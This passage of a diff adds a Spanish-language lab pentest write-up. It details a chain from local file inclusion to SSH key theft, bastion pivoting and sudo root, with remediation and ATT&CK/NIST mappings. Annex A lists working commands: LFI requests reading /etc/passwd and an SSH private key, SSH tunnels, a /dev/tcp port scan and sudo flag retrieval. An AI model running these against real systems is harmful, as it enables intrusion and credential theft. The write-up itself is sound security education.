+<li><strong>Impacto:</strong> divulgación no autenticada de cualquier archivo legible por <code>www-data</code>. En este caso permitió leer el código fuente, <code>/etc/passwd</code> y, críticamente, la clave privada SSH de <code>webops</code>, lo que condujo al compromiso remoto del servidor web.</li>
+<li><strong>Remediación:</strong> sustituir el acceso directo por una lista blanca de documentos permitidos; normalizar con <code>realpath()</code> y comprobar que la ruta resuelta está dentro del directorio base; no usar <code>readfile()</code> con entrada del usuario; configurar <code>open_basedir</code> en PHP; ejecutar la aplicación con un usuario dedicado sin acceso a directorios home.</li>
+</ul>
+<h3 id="f-02-clave-privada-ssh-de-webops-expuesta-y-con-permisos-inseguros">F-02 — Clave privada SSH de <code>webops</code> expuesta y con permisos inseguros</h3>
+<ul>
+<li><strong>Descripción:</strong> <code>/home/webops/.ssh/id_rsa</code> tenía permisos <code>0644</code> y el directorio <code>.ssh</code> <code>0755</code>, permitiendo que <code>www-data</code> leyera la clave a través de la LFI. La clave estaba autorizada para el acceso SSH de <code>webops</code>.</li>
+<li><strong>Impacto:</strong> acceso autenticado como <code>webops</code> en <code>www</code>; lectura de <code>.inventory</code>; punto de partida del pivoting.</li>
+<li><strong>Remediación:</strong> retirar claves privadas de servidores que no las necesiten; usar claves por host o certificados SSH de corta duración; permisos <code>0600</code> para claves y <code>0700</code> para <code>.ssh</code>; rotar la clave expuesta y revisar <code>authorized_keys</code>; monitorizar el acceso a archivos de claves.</li>
+</ul>
+<h3 id="f-03-credenciales-en-texto-plano-en-archivos-ocultos">F-03 — Credenciales en texto plano en archivos ocultos</h3>
+<ul>
+<li><strong>Descripción:</strong> <code>~/.inventory</code> en <code>www</code> contenía usuario y contraseña de <code>jump@bastion</code>; <code>~/.next</code> en <code>bastion</code> contenía usuario y contraseña de <code>auditor@secure</code>.</li>
+<li><strong>Impacto:</strong> reutilización de credenciales y movimiento lateral directo al bastión y al servidor seguro. El bastión, concebido como protección de la red interna, se convirtió en el camino hacia ella.</li>
+<li><strong>Remediación:</strong> eliminar credenciales en texto plano; usar un gestor de secretos o credenciales efímeras; autenticación SSH por certificados; MFA en el bastión; rotar todas las credenciales; auditar periódicamente los directorios home en busca de secretos.</li>
+</ul>
+<h3 id="f-04-sudo-sin-contrasena-con-privilegios-totales-en-secure">F-04 — <code>sudo</code> sin contraseña con privilegios totales en <code>secure</code></h3>
+<ul>
+<li><strong>Descripción:</strong> el usuario <code>auditor</code> puede ejecutar cualquier comando como root sin contraseña (<code>(ALL) NOPASSWD: ALL</code>).</li>
+<li><strong>Impacto:</strong> escalada local trivial a <code>root</code>; lectura de <code>/root/flag.txt</code>; compromiso total del servidor seguro.</li>
+<li><strong>Remediación:</strong> eliminar <code>NOPASSWD: ALL</code>; aplicar mínimo privilegio con reglas específicas en <code>/etc/sudoers.d</code>; exigir contraseña/MFA; registrar y alertar sobre el uso de <code>sudo</code>; restringir <code>SETENV</code>/<code>NOEXEC</code>; revisar si la cuenta necesita <code>sudo</code> en absoluto.</li>
+</ul>
+<h3 id="f-05-reenvio-ssh-y-movimiento-lateral-sin-restricciones-a-traves-del-bastion">F-05 — Reenvío SSH y movimiento lateral sin restricciones a través del bastión</h3>
+<ul>
+<li><strong>Descripción:</strong> el bastión acepta SSH desde el segmento corp y permite reenvío de puertos local (<code>-L</code>) hacia el segmento interno por defecto. No se observaron restricciones de destino (<code>PermitOpen</code>), MFA ni controles que limiten el pivoting una vez obtenidas las credenciales de <code>jump</code>.</li>
+<li><strong>Impacto:</strong> un atacante que comprometa <code>www</code> y obtenga las credenciales del bastión puede atravesar la segmentación y alcanzar <code>secure:22</code> en <code>10.10.3.0/24</code>.</li>
+<li><strong>Remediación:</strong> deshabilitar o restringir <code>AllowTcpForwarding</code> (<code>no</code>, o <code>local</code> solo si es imprescindible); usar <code>PermitOpen</code> para limitar destinos aprobados; <code>AllowAgentForwarding no</code>; <code>GatewayPorts no</code>; ACLs de red entre segmentos; MFA y restricción por IP de origen; PAM/jump host con grabación de sesión; monitorización de túneles y conexiones laterales.</li>
+</ul>
+<h3 id="f-06-divulgacion-de-versiones-y-endurecimiento-web-insuficiente">F-06 — Divulgación de versiones y endurecimiento web insuficiente</h3>
+<ul>
+<li><strong>Descripción:</strong> HTTP sin TLS, cabecera <code>Server: Apache/2.4.52 (Ubuntu)</code> expuesta y ausencia de cabeceras de seguridad (CSP, X-Frame-Options, X-Content-Type-Options, HSTS, Referrer-Policy).</li>
+<li><strong>Impacto:</strong> bajo; facilita el reconocimiento y expone el tráfico a intercepción.</li>
+<li><strong>Remediación:</strong> HTTPS con HSTS, cabeceras de seguridad, <code>ServerTokens Prod</code> y <code>ServerSignature Off</code>, mantener Apache actualizado, restringir <code>server-status</code> a localhost y eliminar archivos innecesarios.</li>
+</ul>
+<hr />
+<h2 id="7-mapeo-mitre-attck">7. Mapeo MITRE ATT&amp;CK</h2>
+<table>
+<thead>
+<tr>
+<th>Táctica</th>
+<th>Técnica</th>
+<th>ID</th>
+<th>Uso en la auditoría</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Reconnaissance</td>
+<td>Active Scanning: Vulnerability Scanning</td>
+<td>T1595.002</td>
+<td>Nmap y ffuf sobre <code>10.10.2.10</code></td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>Exploit Public-Facing Application</td>
+<td>T1190</td>
+<td>LFI en <code>index.php?page=</code></td>
+</tr>
+<tr>
+<td>Discovery</td>
+<td>File and Directory Discovery</td>
+<td>T1083</td>
+<td>Lectura de <code>/etc/passwd</code>, <code>index.php</code>, <code>.inventory</code>, <code>.next</code></td>
+</tr>
+<tr>
+<td>Credential Access</td>
+<td>Unsecured Credentials: Private Keys</td>
+<td>T1552.004</td>
+<td>Exfiltración de <code>id_rsa</code> de <code>webops</code></td>
+</tr>
+<tr>
+<td>Credential Access</td>
+<td>Unsecured Credentials: Credentials In Files</td>
+<td>T1552.001</td>
+<td>Credenciales en <code>.inventory</code> y <code>.next</code></td>
+</tr>
+<tr>
+<td>Discovery</td>
+<td>Remote System Discovery</td>
+<td>T1018</td>
+<td><code>/etc/hosts</code>, ping sweep de <code>10.10.3.0/24</code></td>
+</tr>
+<tr>
+<td>Discovery</td>
+<td>Network Service Discovery</td>
+<td>T1046</td>
+<td>Nmap, escaneo con <code>/dev/tcp</code> y Python</td>
+</tr>
+<tr>
+<td>Lateral Movement</td>
+<td>Remote Services: SSH</td>
+<td>T1021.004</td>
+<td>SSH a <code>www</code>, <code>bastion</code> y <code>secure</code></td>
+</tr>
+<tr>
+<td>Command and Control / Lateral Movement</td>
+<td>Protocol Tunneling</td>
+<td>T1572</td>
+<td>Túneles SSH locales (<code>-L</code>) a través de <code>www</code> y <code>bastion</code></td>
+</tr>
+<tr>
+<td>Privilege Escalation</td>
+<td>Abuse Elevation Control Mechanism: Sudo</td>
+<td>T1548.003</td>
+<td><code>sudo -l</code>, <code>sudo id</code>, <code>sudo cat /root/flag.txt</code></td>
+</tr>
+<tr>
+<td>Discovery</td>
+<td>System Information Discovery</td>
+<td>T1082</td>
+<td><code>id</code>, <code>hostname</code>, <code>ip addr</code>, <code>uname</code></td>
+</tr>
+<tr>
+<td>Collection</td>
+<td>Data from Local System</td>
+<td>T1005</td>
+<td>Lectura de <code>/root/flag.txt</code></td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="8-remediacion-priorizada">8. Remediación priorizada</h2>
+<h3 id="inmediata-024-h">Inmediata (0–24 h)</h3>
+<ol>
+<li><strong>Rotar secretos:</strong> revocar la clave SSH de <code>webops</code>, rotar las contraseñas de <code>jump</code> y <code>auditor</code>, eliminar claves no autorizadas de <code>authorized_keys</code> e invalidar sesiones activas.</li>
+<li><strong>Mitigar la LFI:</strong> aplicar un parche urgente o una regla WAF que bloquee <code>../</code>, rutas absolutas, <code>php://</code> y nombres sensibles (<code>id_rsa</code>, <code>passwd</code>) en <code>page</code>; retirar temporalmente el visor si no se puede parchear.</li>
+<li><strong>Retirar <code>NOPASSWD: ALL</code></strong> de <code>auditor</code> en <code>secure</code>.</li>
+<li><strong>Eliminar <code>.inventory</code> y <code>.next</code></strong> y cualquier otro secreto en texto plano.</li>
+</ol>
+<h3 id="corto-plazo-17-dias">Corto plazo (1–7 días)</h3>
+<ol start="5">
+<li>Reescribir el visor de documentos con lista blanca, <code>realpath()</code> y verificación de directorio base; añadir <code>open_basedir</code>.</li>
+<li>Corregir permisos: <code>id_rsa</code> <code>0600</code>, <code>.ssh</code> <code>0700</code>; retirar claves privadas del servidor web.</li>
+<li>Endurecer el bastión: <code>AllowTcpForwarding no</code> o <code>PermitOpen</code> restringido, <code>AllowAgentForwarding no</code>, MFA, ACLs por IP de origen, registro de sesiones.</li>
+<li>Revisar la segmentación: limitar el acceso SSH desde el segmento corp/web al bastión y desde el bastión a <code>10.10.3.0/24</code> únicamente a los destinos necesarios.</li>
+<li>Habilitar detección: alertas por patrones de LFI en Apache, accesos a <code>.ssh</code>/archivos de credenciales, uso de <code>sudo</code> y túneles SSH.</li>
+</ol>
+<h3 id="largo-plazo">Largo plazo</h3>
+<ol start="10">
+<li>Implantar gestión centralizada de secretos y certificados SSH de corta duración (zero standing privileges).</li>
+<li>Incorporar revisión de código seguro, SAST/DAST y pruebas de validación de entrada en el ciclo de desarrollo.</li>
+<li>Realizar ejercicios periódicos de red team/blue team para validar detección y respuesta ante pivoting.</li>
+</ol>
+<hr />
+<h2 id="9-mapeo-nist-csf-20-resumen">9. Mapeo NIST CSF 2.0 (resumen)</h2>
+<table>
+<thead>
+<tr>
+<th>Función</th>
+<th>Acción recomendada</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>GOVERN (GV)</strong></td>
+<td>Definir política de gestión de secretos, mínimo privilegio y segmentación; asignar responsables.</td>
+</tr>
+<tr>
+<td><strong>IDENTIFY (ID)</strong></td>
+<td>Inventariar activos, cuentas, claves SSH y credenciales almacenadas en los servidores.</td>
+</tr>
+<tr>
+<td><strong>PROTECT (PR)</strong></td>
+<td>MFA en bastión, certificados SSH efímeros, permisos correctos, <code>sudo</code> restringido, TLS y cabeceras.</td>
+</tr>
+<tr>
+<td><strong>DETECT (DE)</strong></td>
+<td>Monitorizar LFI, accesos a archivos sensibles, conexiones SSH laterales y uso anómalo de <code>sudo</code>.</td>
+</tr>
+<tr>
+<td><strong>RESPOND (RS)</strong></td>
+<td>Protocolo de rotación de credenciales, revocación de claves, aislamiento de hosts y análisis forense.</td>
+</tr>
+<tr>
+<td><strong>RECOVER (RC)</strong></td>
+<td>Reconstruir hosts comprometidos, validar segmentación y restaurar servicios desde imágenes confiables.</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="10-conclusion">10. Conclusión</h2>
+<p>La cadena de compromiso se sostiene sobre tres debilidades encadenadas: una lectura arbitraria de archivos sin autenticación en la aplicación web, una clave privada SSH legible por el servidor web y credenciales en texto plano almacenadas en los directorios home de los administradores. El bastión, que debería actuar como frontera hacia la red interna, permitió el pivoting con las credenciales obtenidas y sin controles adicionales de reenvío o MFA. Finalmente, una regla de <code>sudo</code> excesivamente permisiva en <code>secure</code> convirtió el acceso como <code>auditor</code> en un compromiso total como <code>root</code>.</p>
+<p>La flag final obtenida fue:</p>
+<pre><code>PivotLabs{...}
+</code></pre>
+<hr />
+<h2 id="anexo-a-comandos-utilizados">Anexo A — Comandos utilizados</h2>
+<pre><code class="language-bash"># Reconocimiento
+ip route get 10.10.2.10
+nmap -Pn -sT -p- --min-rate 2000 -T4 10.10.2.10 -oN nmap_all.txt
+nmap -Pn -sT -sV -sC -p22,80 10.10.2.10 -oN nmap_sv.txt
+curl -si http://10.10.2.10/
+curl -s http://10.10.2.10/ | grep -E '&lt;title&gt;|page='
+curl -s &quot;http://10.10.2.10/?page=welcome.txt&quot;
+curl -s &quot;http://10.10.2.10/?page=status.txt&quot;
+ffuf -u http://10.10.2.10/FUZZ -w /usr/share/wordlists/dirb/common.txt -mc 200,301,302,403 -t 50
+
+# LFI y exfiltración de la clave SSH
+curl -s &quot;http://10.10.2.10/?page=../../../../etc/passwd&quot;
+curl -s &quot;http://10.10.2.10/?page=/var/www/html/index.php&quot;
+curl -s &quot;http://10.10.2.10/?page=/home/webops/.ssh/id_rsa&quot; -o loot/webops_id_rsa
+chmod 600 loot/webops_id_rsa
+ssh-keygen -y -f loot/webops_id_rsa &gt;/dev/null &amp;&amp; echo &quot;clave SSH valida&quot;
+
+# Foothold en www
+ssh -i loot/webops_id_rsa webops@10.10.2.10 'id; hostname; ip -brief addr; ls -la; cat ~/.inventory'
+
+# Pivote 1: www -&gt; bastion
+ssh -i loot/webops_id_rsa -f -N -L 127.0.0.1:2222:10.10.2.20:22 webops@10.10.2.10
+sshpass -p '[REDACTED]' ssh -p 2222 jump@127.0.0.1 \
+  'hostname; ip -brief addr; cat ~/.next; cat /etc/hosts'
+
+# Descubrimiento del segmento interno
+sshpass -p '[REDACTED]' ssh -p 2222 jump@127.0.0.1 \
+  'for i in $(seq 1 254); do (ping -c1 -W1 10.10.3.$i &gt;/dev/null 2&gt;&amp;1 &amp;&amp; echo &quot;UP 10.10.3.$i&quot;) &amp; done; wait' | sort
+sshpass -p '[REDACTED]' ssh -p 2222 jump@127.0.0.1 \
+  'for p in $(seq 1 1024); do (echo &gt;/dev/tcp/10.10.3.30/$p) 2&gt;/dev/null &amp;&amp; echo &quot;open $p&quot;; done'
+
+# Pivote 2: bastion -&gt; secure
+nohup sshpass -p '[REDACTED]' ssh -p 2222 \
+  -N -L 127.0.0.1:2223:10.10.3.30:22 jump@127.0.0.1 &gt;/dev/null 2&gt;&amp;1 &amp;
+
+# Acceso a secure
+sshpass -p '[REDACTED]' ssh -p 2223 auditor@127.0.0.1 'id; hostname'
+
+# Escalada y flag
+sshpass -p '[REDACTED]' ssh -p 2223 auditor@127.0.0.1 'sudo -l'
+sshpass -p '[REDACTED]' ssh -p 2223 auditor@127.0.0.1 \
+  'id; sudo id; sudo ls -l /root/flag.txt; sudo cat /root/flag.txt'
+</code></pre>
+<h2 id="anexo-b-credenciales-comprometidas-entorno-de-laboratorio">Anexo B — Credenciales comprometidas (entorno de laboratorio)</h2>
+<blockquote>
+<p><strong>Versión pública sanitizada.</strong> Las contraseñas y el valor interno de la flag se sustituyeron por <code>[REDACTED]</code> y <code>PivotLabs{...}</code> en el texto, y se difuminaron en las capturas de evidencia.</p>
+</blockquote>
+<table>
+<thead>
+<tr>
+<th>Host</th>
+<th>Usuario</th>
+<th>Secreto</th>
+<th>Origen</th>
+<th>Acción requerida</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>www</code> (<code>10.10.2.10</code>)</td>
+<td><code>webops</code></td>
+<td>Clave privada SSH</td>
+<td><code>/home/webops/.ssh/id_rsa</code> (0644) vía LFI</td>
+<td>Revocar y rotar</td>
+</tr>
+<tr>
+<td><code>bastion</code> (<code>10.10.2.20</code>)</td>
+<td><code>jump</code></td>
+<td><code>[REDACTED]</code></td>
+<td><code>~/.inventory</code> en <code>www</code></td>
+<td>Rotar</td>
+</tr>
+<tr>
+<td><code>secure</code> (<code>10.10.3.30</code>)</td>
+<td><code>auditor</code></td>
+<td><code>[REDACTED]</code></td>
+<td><code>~/.next</code> en <code>bastion</code></td>
+<td>Rotar</td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p>Estas credenciales pertenecen al laboratorio y deben considerarse comprometidas. En un entorno real deben rotarse de inmediato y nunca reutilizarse.</p>
+</blockquote>
+<h2 id="anexo-c-evidencias-y-archivos">Anexo C — Evidencias y archivos</h2>
+<table>
+<thead>
+<tr>
+<th>Archivo</th>
+<th>Descripción</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>BASTION_CHAIN_Writeup.pdf</code></td>
+<td>Informe completo en PDF (A4) con evidencias visuales</td>
+</tr>
+<tr>
+<td><code>BASTION_CHAIN_Writeup.md</code></td>
+<td>Fuente del informe en Markdown (versión pública sanitizada)</td>
+</tr>
+<tr>
+<td><code>BASTION_CHAIN_Writeup.html</code></td>
+<td>Versión HTML con estilos</td>
+</tr>
+<tr>
+<td><code>evidencias/evidencia_1_recon_lfi.png</code></td>
+<td>Reconocimiento, LFI y exfiltración de la clave SSH</td>
+</tr>
+<tr>
+<td><code>evidencias/evidencia_2_www_bastion.png</code></td>
+<td>Acceso a <code>www</code>, <code>.inventory</code>, túnel y <code>.next</code> en el bastión (credenciales difuminadas)</td>
+</tr>
+<tr>
+<td><code>evidencias/evidencia_3_red_interna_secure.png</code></td>
+<td>Descubrimiento de <code>10.10.3.0/24</code>, escaneo y acceso a <code>secure</code> (contraseñas difuminadas)</td>
+</tr>
+<tr>
+<td><code>evidencias/evidencia_4_privesc_flag.png</code></td>
+<td><code>sudo -l</code>, root y flag final (contraseñas y flag difuminadas)</td>
+</tr>
+<tr>
+<td><code>evidencias/validacion_flag.png</code></td>
+<td>Captura de validación de la flag en la plataforma (valor interno difuminado)</td>
+</tr>
+<tr>
+<td><code>README.md</code></td>
+<td>Índice del paquete público</td>
+</tr>
+</tbody>
+</table>
+<h2 id="anexo-d-flag">Anexo D — Flag</h2>
+<pre><code>PivotLabs{...}
+</code></pre>
+</body>
+</html>
